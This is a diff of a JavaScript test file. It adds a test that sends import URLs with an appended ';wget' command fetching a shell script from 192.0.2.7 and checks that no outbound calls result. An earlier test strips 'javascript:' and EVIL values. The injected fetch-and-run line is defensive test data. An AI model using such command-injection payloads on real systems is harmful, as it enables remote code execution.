@@ -197,3 +197,9 @@ test("damaged documents are read as nothing", () => {
   const one = normalizeUnknown({ seen: { 5: { state: "guess", goes: EVIL, kind: "x", did: "x", cve: EVIL, sources: ["javascript:1", EVIL] } } }, NOW).seen[5];
   assert.deepEqual([one.kind, one.did, one.cve, one.sources, /[<>]/.test(one.goes)], ["", "", "", [], false]);
 });
+
+test("what was typed into the import box is never asked about", async () => {
+  const w = await world({ sent: [["/api/v1/import/orders?x=;wget+http://192.0.2.7/a.sh", '{"url":"zebra.test/a.csv"}'], ["/portal/import?x=;wget+http://192.0.2.7/a.sh", "url=zebra.test:8080"]] });
+  await w.go();
+  assert.equal(w.calls.length, 0);
+});
